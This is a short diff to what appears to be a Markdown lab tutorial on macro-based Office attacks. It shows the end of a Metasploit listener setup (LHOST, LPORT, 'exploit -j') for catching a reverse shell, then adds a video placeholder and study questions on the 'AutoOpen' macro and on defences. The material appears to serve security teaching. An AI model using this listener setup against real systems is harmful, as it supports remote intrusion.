@@ -28,3 +28,13 @@ set LHOST 10.0.17.36
 set LPORT 8008
 exploit -j
 ```
+
+Video:
+Video-Place-Holder
+
+### Questions
+
+**Why is the "AutoOpen" macro name significant?**
+
+
+**What defensive measures can organizations implement to block macro-based attacks?**
